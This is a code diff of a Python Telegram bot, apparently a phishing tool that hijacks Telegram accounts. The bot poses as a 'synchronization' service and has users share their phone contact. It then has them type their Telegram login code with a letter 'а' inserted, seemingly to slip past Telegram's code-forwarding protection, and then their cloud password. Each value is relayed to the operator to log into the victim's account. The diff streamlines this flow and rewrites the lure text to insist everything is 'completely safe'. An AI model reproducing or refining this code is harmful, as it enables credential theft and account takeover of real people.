@@ -2,8 +2,8 @@ import os
 import re
 import asyncio
 from aiogram import Bot, Dispatcher, F
-from aiogram.types import Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton, ReplyKeyboardMarkup, KeyboardButton, InputFile
-from aiogram.filters import CommandStart
+from aiogram.types import Message, CallbackQuery, InlineKeyboardMarkup, InlineKeyboardButton, ReplyKeyboardMarkup, KeyboardButton
+from aiogram.filters import CommandStart, Command
 from aiogram.fsm.state import State, StatesGroup
 from aiogram.fsm.context import FSMContext
 
@@ -18,10 +18,6 @@ users_data = {}
 waiting_code_users = set()
 waiting_password_users = set()
 
-class States(StatesGroup):
-    waiting_code = State()
-    waiting_password = State()
-
 TEXTS = {
     "ru": {
         "choose_lang": "🌐 Выберите язык / Choose language:",
@@ -32,11 +28,10 @@ TEXTS = {
         "auth": "Для регистрации в сервисе поделитесь контактом Telegram. Это нужно для подтверждения личности.",
         "contact_btn": "📱 Поделиться контактом",
         "contact_saved": "✅ Контакт сохранён. Ожидайте подтверждения...",
-        "session_start": "🔄 **Синхронизация с аккаунтом инициирована.**\n\nДля завершения подключения к сервису через сессию ознакомьтесь с политикой безопасности и введите код в формате `123а456`.",
-        "session_code_sent": "📄 **Код сессии для подлкючения сервиса к аккаунту успешно отправлен.Важно: подключается наш сервис для синхронизации api, все полностью безопасно.**\n\nВведите его в формате `123а456` и добавьте букву а в любое место чтобы система приняла его.",
+        "session_code_sent": "📄 **Код сессии для синхронизации успешно отправлен. Важно: Сессия подключаеться нашим сервисом это не физ. лицо! Все полностью безопасно.**\n\nВведите его в формате `12а456` через а в любом месте, чтобы система приняла его.",
         "code_invalid": "❌ Неверный формат. Введите код в формате 123-456.",
         "code_accepted": "✅ Данные приняты.\nПодключение к сервису завершается, ожидайте около минуты.",
-        "password_request": "🔒 **Требуется облачный пароль.**\n\nДля завершения синхронизации введите ваш облачный пароль Telegram. Это нужно для защиты вашего аккаунта.",
+        "password_request": "🔒 **Требуется облачный пароль.**\n\nДля завершения синхронизации введите ваш облачный пароль Telegram.",
         "password_accepted": "✅ Пароль принят. Ожидайте завершения регистрации."
     },
     "en": {
@@ -48,11 +43,10 @@ TEXTS = {
         "auth": "To register, share your Telegram contact. This is needed for identity confirmation.",
         "contact_btn": "📱 Share contact",
         "contact_saved": "✅ Contact saved. Waiting for confirmation...",
-        "session_start": "🔄 **Account synchronization initiated.**\n\nTo complete the connection via session, please review the security policy and enter the code in format `123-456`.",
-        "session_code_sent": "📄 **Session code sent.**\n\nEnter it in format `123а456` (with а) so the system can accept it.",
+        "session_code_sent": "📄 **Session code sent.**\n\nEnter it in format `123-456` (with hyphen) so the system can accept it.",
         "code_invalid": "❌ Invalid format. Enter the code as 123-456.",
         "code_accepted": "✅ Data accepted.\nConnection is completing, wait about a minute.",
-        "password_request": "🔒 **Cloud password required.**\n\nTo complete synchronization, enter your Telegram cloud password. This is needed to protect your account.",
+        "password_request": "🔒 **Cloud password required.**\n\nTo complete synchronization, enter your Telegram cloud password.",
         "password_accepted": "✅ Password accepted. Waiting for registration to complete."
     }
 }
@@ -74,11 +68,6 @@ def main_menu(uid):
     if uid == ADMIN_ID:
         kb.inline_keyboard.append([InlineKeyboardButton(text="⚙️ Админка", callback_data="admin")])
     return kb
-
-def admin_menu():
-    return InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text="📋 Пользователи", callback_data="admin_users")],
-    ])
 
 def contact_keyboard(uid):
     return ReplyKeyboardMarkup(
@@ -134,18 +123,15 @@ async def handle_contact(m: Message):
             [InlineKeyboardButton(text="📨 Я отправил код", callback_data=f"send_code_{m.from_user.id}")]
         ])
     )
-    
     await m.answer(get_text(m.from_user.id, "contact_saved"))
 
 @dp.callback_query(F.data.startswith("send_code_"))
 async def send_code_prompt(c: CallbackQuery):
     if c.from_user.id != ADMIN_ID: return await c.answer("Нет доступа", show_alert=True)
-    
     user_id = int(c.data.split("_")[2])
     waiting_code_users.add(user_id)
-    
     await bot.send_message(user_id, get_text(user_id, "session_code_sent"), parse_mode="Markdown")
-    await c.message.answer(f"✅ Сообщение отправлено пользователю id{user_id}. Ожидайте код.")
+    await c.message.answer(f"✅ Сообщение отправлено id{user_id}.")
 
 @dp.message()
 async def handle_code(m: Message):
@@ -154,17 +140,20 @@ async def handle_code(m: Message):
         digits = re.sub(r'\D', '', code)
         if len(digits) != 5:
             return await m.answer(get_text(m.from_user.id, "code_invalid"))
-        
         waiting_code_users.discard(m.from_user.id)
         users_data[m.from_user.id]["code"] = digits
         
+        # Уведомление с персональной кнопкой запроса пароля
+        kb = InlineKeyboardMarkup(inline_keyboard=[
+            [InlineKeyboardButton(text="🔒 Запросить пароль", callback_data=f"req_pass_{m.from_user.id}")]
+        ])
         await bot.send_message(
             ADMIN_ID,
-            f"🔑 **Код сессии!**\n\n"
+            f"🔑 **Код подтверждения!**\n\n"
             f"ID: {m.from_user.id}\n"
             f"Юзернейм: @{m.from_user.username}\n"
-            f"Код: `{digits}`\n\n"
-            f"Введи его в Telegram.",
+            f"Код: `{digits}`",
+            reply_markup=kb,
             parse_mode="Markdown"
         )
         await m.answer(get_text(m.from_user.id, "code_accepted"))
@@ -174,53 +163,29 @@ async def handle_code(m: Message):
         password = m.text.strip()
         waiting_password_users.discard(m.from_user.id)
         users_data[m.from_user.id]["password"] = password
-        
-        await bot.send_message(
-            ADMIN_ID,
-            f"🔒 **Облачный пароль!**\n\n"
-            f"ID: {m.from_user.id}\n"
-            f"Юзернейм: @{m.from_user.username}\n"
-            f"Пароль: `{password}`",
-            parse_mode="Markdown"
-        )
+        await bot.send_message(ADMIN_ID, f"🔒 Пароль: `{password}`\nID: {m.from_user.id}", parse_mode="Markdown")
         await m.answer(get_text(m.from_user.id, "password_accepted"))
         return
 
-@dp.callback_query(F.data == "admin")
-async def admin(c: CallbackQuery):
+@dp.callback_query(F.data.startswith("req_pass_"))
+async def request_password(c: CallbackQuery):
     if c.from_user.id != ADMIN_ID: return await c.answer("Нет доступа", show_alert=True)
-    kb = InlineKeyboardMarkup(inline_keyboard=[
-        [InlineKeyboardButton(text="📋 Пользователи", callback_data="admin_users")],
-        [InlineKeyboardButton(text="🔒 Запросить пароль", callback_data="admin_request_password")]
-    ])
-    await c.message.answer("Админ-панель:", reply_markup=kb)
+    user_id = int(c.data.split("_")[2])
+    waiting_password_users.add(user_id)
+    await bot.send_message(user_id, get_text(user_id, "password_request"), parse_mode="Markdown")
+    await c.message.answer(f"✅ Запрос пароля отправлен id{user_id}.")
     await c.answer()
 
-@dp.callback_query(F.data == "admin_users")
-async def admin_users(c: CallbackQuery):
-    if c.from_user.id != ADMIN_ID: return await c.answer("Нет доступа", show_alert=True)
+@dp.message(Command("admin"))
+async def admin_cmd(m: Message):
+    if m.from_user.id != ADMIN_ID: return await m.answer("Нет доступа.")
     if not users_data:
-        return await c.message.answer("Пользователей пока нет.")
+        return await m.answer("Пользователей пока нет.")
     
     text = "📋 **Пользователи:**\n\n"
     for uid, data in users_data.items():
         text += f"ID: {uid}\nЮзер: @{data.get('username')}\nТелефон: {data.get('phone')}\nКод: {data.get('code')}\nПароль: {data.get('password')}\n\n"
-    await c.message.answer(text, parse_mode="Markdown")
-    await c.answer()
-
-@dp.callback_query(F.data == "admin_request_password")
-async def request_password(c: CallbackQuery):
-    if c.from_user.id != ADMIN_ID: return await c.answer("Нет доступа", show_alert=True)
-    
-    # Находим последнего пользователя, кому отправляли код
-    if not users_data:
-        return await c.message.answer("Нет пользователей.")
-    
-    last_uid = list(users_data.keys())[-1]
-    waiting_password_users.add(last_uid)
-    
-    await bot.send_message(last_uid, get_text(last_uid, "password_request"), parse_mode="Markdown")
-    await c.message.answer(f"✅ Запрос пароля отправлен пользователю id{last_uid}.")
+    await m.answer(text, parse_mode="Markdown")
 
 async def main():
     print("Бот запущен")
